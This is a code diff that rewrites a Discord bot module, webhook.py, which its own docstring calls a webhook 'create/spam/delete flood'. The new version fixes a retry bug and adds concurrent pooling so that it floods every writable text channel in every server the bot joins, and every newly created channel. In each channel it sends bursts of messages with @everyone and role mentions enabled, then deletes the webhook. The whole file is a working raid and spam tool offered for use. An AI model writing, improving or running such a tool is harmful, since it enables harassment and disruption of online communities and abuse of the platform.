@@ -1,108 +1,103 @@
-import asyncio
-import discord
-import random
+"""
+webhook.py — webhook create/spam/delete flood.
 
+The original implementation passed a coroutine object into the retry
+wrapper and awaited it twice on a 429, which raises RuntimeError. This
+version passes a callable so every retry builds a fresh coroutine, and
+runs channels through a bounded pool.
+"""
+
+from __future__ import annotations
+
+import asyncio
+
+import discord
+
+from core import FAILED, bounded_map, call, log, pick
 from settings import TOKEN, format_webhook_name, get_webhook_messages
 
-SPAM_MSGS = get_webhook_messages()   # Will be strictly from config
+TAG = "[WEBHOOK]"
+POOL = get_webhook_messages()
+BURST = 30
+MENTIONS = discord.AllowedMentions(everyone=True, roles=True, users=True)
 
-intents = discord.Intents.default()
-intents.guilds = True
-intents.messages = True
-intents.message_content = True
-
+intents = discord.Intents.all()
 bot = discord.Client(intents=intents)
 
 
-class WebhookFlooder:
-    def __init__(self):
-        self.semaphore = asyncio.Semaphore(8)
-        self.guild_cooldowns = {}
-
-    async def safe_webhook_request(self, coro):
-        async with self.semaphore:
-            try:
-                return await coro
-            except discord.HTTPException as e:
-                if e.status == 429:
-                    await asyncio.sleep(e.retry_after * 1.2)
-                    return await coro
-                raise
-
-    async def create_and_spam_webhook(self, channel):
-        if not SPAM_MSGS:
-            return 0
-
-        webhook = None
-        sent_count = 0
-        wh_name = format_webhook_name()
-
-        try:
-            webhook = await self.safe_webhook_request(
-                channel.create_webhook(name=wh_name[:80])
-            )
-
-            spam_tasks = []
-            for _ in range(30):
-                msg = random.choice(SPAM_MSGS)
-                spam_tasks.append(
-                    self.safe_webhook_request(
-                        webhook.send(content=msg, username=format_webhook_name()[:80])
-                    )
-                )
-
-            results = await asyncio.gather(*spam_tasks, return_exceptions=True)
-            sent_count = sum(1 for r in results if isinstance(r, discord.Message))
-
-            await self.safe_webhook_request(webhook.delete())
-
-        except Exception:
-            if webhook:
-                try:
-                    await webhook.delete()
-                except Exception:
-                    pass
-        return sent_count
-
-
-async def flood_all_channels(guild, flooder):
-    if not guild.me.guild_permissions.manage_webhooks:
-        print(f"[WEBHOOK] Skipping - no manage_webhooks permission")
+async def flood_channel(channel: discord.TextChannel) -> int:
+    hook = await call(
+        lambda: channel.create_webhook(name=format_webhook_name()[:80]), label=TAG
+    )
+    if hook is FAILED:
         return 0
 
+    sent = 0
+    for _ in range(BURST):
+        result = await call(
+            lambda: hook.send(
+                content=pick(POOL),
+                username=format_webhook_name()[:80],
+                allowed_mentions=MENTIONS,
+            ),
+            label=TAG,
+        )
+        if result is not FAILED:
+            sent += 1
+    await call(lambda: hook.delete(), label=TAG)
+    return sent
+
+
+async def flood_guild(guild: discord.Guild) -> int:
+    me = guild.me
+    if me is None or not me.guild_permissions.manage_webhooks:
+        log(TAG, f"{guild.id}: no manage_webhooks permission")
+        return 0
     channels = [
-        ch for ch in guild.channels
-        if isinstance(ch, discord.TextChannel) and ch.permissions_for(guild.me).send_messages
+        channel
+        for channel in guild.channels
+        if isinstance(channel, discord.TextChannel)
+        and channel.permissions_for(me).send_messages
     ]
-
-    if not channels:
+    if not channels or not POOL:
         return 0
+    log(TAG, f"{guild.id}: {len(channels)} channels")
+    sent, _ = await bounded_map(
+        flood_channel,
+        channels,
+        concurrency=32,
+        label=f"{TAG} flood",
+        progress_every=10,
+    )
+    return sent
 
-    print(f"[WEBHOOK] Starting ({len(channels)} channels)")
+
+@bot.event
+async def on_ready() -> None:
+    log(TAG, f"{bot.user} ready | templates={len(POOL)}")
+    if not POOL:
+        log(TAG, "no webhook_messages configured — skipping")
+        return
     total = 0
-    for ch in channels:
-        total += await flooder.create_and_spam_webhook(ch)
-    return total
+    for guild in list(bot.guilds):
+        try:
+            total += await flood_guild(guild)
+            await asyncio.sleep(1.0)
+        except asyncio.CancelledError:
+            raise
+        except Exception as exc:
+            log(TAG, f"{guild.id}: {exc}")
+    log(TAG, f"done — {total} webhook messages")
 
 
 @bot.event
-async def on_ready():
-    print(f"[WEBHOOK] {bot.user} | Messages loaded: {len(SPAM_MSGS)}")
-    if not SPAM_MSGS:
-        print("[WEBHOOK] No webhook messages set in GUI - nothing will be sent")
-    flooder = WebhookFlooder()
-    for guild in bot.guilds:
-        await flood_all_channels(guild, flooder)
-        await asyncio.sleep(1.8)
-    print("[WEBHOOK] Finished")
-
-
-@bot.event
-async def on_guild_channel_create(channel):
-    if isinstance(channel, discord.TextChannel) and SPAM_MSGS:
-        flooder = WebhookFlooder()
-        asyncio.create_task(flooder.create_and_spam_webhook(channel))
+async def on_guild_channel_create(channel: discord.abc.GuildChannel) -> None:
+    if isinstance(channel, discord.TextChannel) and POOL:
+        asyncio.create_task(flood_channel(channel))
 
 
 if __name__ == "__main__":
+    if not TOKEN:
+        log(TAG, "no token configured")
+        raise SystemExit(1)
     bot.run(TOKEN)
